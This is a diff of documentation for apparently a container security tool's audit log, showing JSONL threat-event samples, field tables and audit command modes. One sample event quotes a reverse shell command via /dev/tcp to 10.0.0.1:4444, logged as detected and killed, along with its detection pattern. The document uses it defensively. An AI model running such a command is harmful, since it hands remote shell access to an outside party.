@@ -9,8 +9,8 @@ For the detection engine that produces the threat events (threat levels, automat
 Threat events from the security monitor are logged to one file per UTC day, `~/.coi/audit/<container-name>.<YYYY-MM-DD>.jsonl`:
 
 ```json
-{"id":"6f3f9db2-4c7a-4a1e-9b8e-2d1c0a5e7f41","timestamp":"2026-02-18T10:23:45.123456789Z","level":"critical","category":"process","title":"Reverse shell detected","description":"Process 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' (PID 4321) matches reverse shell pattern 'bash -i'","evidence":{"process":{"pid":4321,"command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","user":"code","pattern":"bash -i","indicators":["bash -i"]}},"action":"killed"}
-{"id":"2c8e1a44-0d5b-4f7c-a3e9-8b6f2d190c57","timestamp":"2026-02-18T10:24:01.005432100Z","level":"high","category":"filesystem","title":"Large workspace write detected","description":"Write 100.00 MB at 25.00 MB/sec (threshold: 50.00 MB)","evidence":{"file_write":{"write_bytes_mb":100,"write_rate_mb_per_sec":25,"threshold_mb":50,"duration":"4s"}},"action":"paused"}
+{"id":"6f3f9db2-4c7a-4a1e-9b8e-2d1c0a5e7f41","timestamp":"2026-02-18T10:23:45.123456789Z","level":"critical","category":"process","title":"Reverse shell detected","description":"Process 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' (PID 4321) matches reverse shell pattern 'bash -i'","evidence":{"process":{"pid":4321,"command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","user":"1000","pattern":"bash -i","indicators":["interactive bash"]}},"action":"killed"}
+{"id":"2c8e1a44-0d5b-4f7c-a3e9-8b6f2d190c57","timestamp":"2026-02-18T10:24:01.005432100Z","level":"high","category":"filesystem","title":"Large workspace write detected","description":"Write 100.00 MB at 50.00 MB/sec (threshold: 50.00 MB)","evidence":{"file_write":{"write_bytes_mb":100,"write_rate_mb_per_sec":50,"threshold_mb":50,"duration":"current interval"}},"action":"paused"}
 {"id":"9b1d7e02-5a3c-4c8f-b6d4-0e2a8c471f36","timestamp":"2026-02-18T10:25:30.892017400Z","level":"high","category":"network","title":"Unexpected network connection","description":"Connection to 192.168.1.100:22: Private address (should be blocked by firewall)","evidence":{"network":{"connection":{"protocol":"tcp","local_addr":"10.47.62.5:51234","remote_addr":"192.168.1.100:22","state":"ESTABLISHED","suspicious":true,"suspect_reason":"Private address (should be blocked by firewall)"},"reason":"Private address (should be blocked by firewall)","remote_host":"192.168.1.100"}},"action":"alerted"}
 ```
 
@@ -62,7 +62,7 @@ Every JSONL threat event and policy record contains these fields:
 | Field | Type | Description |
 |-------|------|-------------|
 | `id` | string | Unique event ID (UUID) |
-| `timestamp` | string | RFC 3339 UTC timestamp of the event |
+| `timestamp` | string | RFC 3339 timestamp. Policy records are UTC; threat events and snapshots use the host's local time with its offset (a UTC host prints `Z`). A day file is named by the UTC day, so a local timestamp can show a different date than its file name |
 | `level` | string | Level: `info`, `warning`, `high`, or `critical`; always `info` for policy records |
 | `category` | string | Event category: `process`, `network`, `filesystem`, `environment`, `auth`, `proc_event`, or a sensitive-file category such as `credential_access` / `persistence`; `policy` for policy records |
 | `title` | string | Short summary, e.g. `Reverse shell detected` |
@@ -74,10 +74,10 @@ Evidence sub-objects (typed per threat kind or policy record, serialized with `o
 
 | Evidence key | Emitted for | Example fields |
 |-------|-------------|-------------|
-| `evidence.process` | Suspicious processes and environment scanning | `pid`, `command`, `pattern`, `indicators` |
+| `evidence.process` | Suspicious processes and environment scanning | `pid`, `command`, `user` (numeric UID on the host), `pattern`, `indicators` |
 | `evidence.network` | Unexpected network connections | `connection` (with `protocol`, `local_addr`, `remote_addr`, `state`), `reason`, `remote_host` |
-| `evidence.filesystem` | Large workspace reads (large container I/O reads where coi cannot tell the workspace disk apart) | `read_bytes_mb`, `read_rate_mb_per_sec`, `threshold_mb` |
-| `evidence.file_write` | Large workspace writes (large container I/O writes where coi cannot tell the workspace disk apart) | `write_bytes_mb`, `write_rate_mb_per_sec`, `threshold_mb` |
+| `evidence.filesystem` | Large workspace reads (large container I/O reads where coi cannot tell the workspace disk apart) | `read_bytes_mb`, `read_rate_mb_per_sec`, `threshold_mb`, `duration` (`current interval`, `<N> poll intervals`, or `sustained`) |
+| `evidence.file_write` | Large workspace writes (large container I/O writes where coi cannot tell the workspace disk apart) | `write_bytes_mb`, `write_rate_mb_per_sec`, `threshold_mb`, `duration` (`current interval`, `<N> poll intervals`, or `sustained`) |
 | `evidence.sensitive_file` | Sensitive-file access (fanotify) | `path`, `access`, `pid` |
 | `evidence.process_count` | Fork-bomb / spawn-rate spikes | `count`, `threshold`, `delta` |
 | `evidence.auth_log` | auth.log / syslog pattern matches | `log_file`, `line`, `pattern` |
@@ -139,11 +139,11 @@ coi audit --file ./session.jsonl --follow
 
 ### Two Operating Modes
 
-**Dump mode** (default, no `--follow`): reads the container's audit log — the legacy `~/.coi/audit/<container>.jsonl` if it exists, then its day files `~/.coi/audit/<container>.<YYYY-MM-DD>.jsonl`, oldest first — and prints it to stdout: the policy records coi wrote when it set up the container and, with monitoring enabled, the security monitoring daemon's threat events and snapshots. Use this to review historical events after a session ends. The container has to exist: for a name Incus no longer lists, `coi audit` fails with `container '<name>' not found`; read the day files directly instead (`cat ~/.coi/audit/<container>.*.jsonl`, or `coi audit --file <path>` for one file). For an existing container without any of these files, `coi audit` fails with `no audit log found for container <name> (coi writes it when it sets up the container's session or network; use --follow for live in-container events)`.
+**Dump mode** (default, no `--follow`): reads the container's audit log — the legacy `~/.coi/audit/<container>.jsonl` if it exists, then its day files `~/.coi/audit/<container>.<YYYY-MM-DD>.jsonl`, oldest first — and prints it to stdout: the policy records coi wrote when it set up the container and, with monitoring enabled, the security monitoring daemon's threat events and snapshots. Use this to review historical events after a session ends. The container has to exist: for a `coi-...` container name Incus no longer lists, `coi audit` fails with `container '<name>' not found`; read the day files directly instead (`cat ~/.coi/audit/<container>.*.jsonl`, or `coi audit --file <path>` for one file). For an existing container without any of these files, `coi audit` fails with `no audit log found for container <name> (coi writes it when it sets up the container's session or network; use --follow for live in-container events)`. Ctrl+C or SIGTERM stops the print, and `coi audit` exits 0 as long as the command it is piped into is still running. If that command quits before the print is done (for example `coi audit ... | head -1` on a large log), `coi audit` ends with a non-zero status (141).
 
 **Follow mode** (`--follow`): pushes a small POSIX-sh collector into the running container via `incus exec` and streams live events as they happen. No daemon is installed — the collector exits when `coi audit` is interrupted. Requires the container to be running.
 
-**File mode** (`--file <path>`): reads exactly one JSONL file (a day file or the legacy single-file log) instead of the container's whole audit history, and overrides every other source, so no container is looked up. With `--follow` (`-f`), it prints the file, then polls it every second for new lines until you press Ctrl+C or send SIGTERM, then exits 0; it does not start the in-container collector. When the file is a day file, the follow continues in the later day files of the same log: when the UTC day changes, coi waits for the next file if no record has been written yet; any other file is followed alone. When a prune of a legacy log replaces the file while `--follow` runs, it reopens the log when the inode at the path changes and resumes after the last line it printed, so it neither goes silent nor repeats lines.
+**File mode** (`--file <path>`): reads exactly one JSONL file (a day file or the legacy single-file log) instead of the container's whole audit history, and overrides every other source, so no container is looked up. Without `--follow`, it prints the file once and stops on Ctrl+C or SIGTERM as dump mode does. With `--follow` (`-f`), it prints the file, then polls it every second for new lines until you press Ctrl+C or send SIGTERM, then exits 0; it does not start the in-container collector. When the file is a day file, the follow continues in the later day files of the same log: when the UTC day changes, coi waits for the next file if no record has been written yet; any other file is followed alone. When a prune of a legacy log replaces the file while `--follow` runs, it reopens the log when the inode at the path changes and resumes after the last line it printed, so it neither goes silent nor repeats lines.
 
 ### Event Format
 
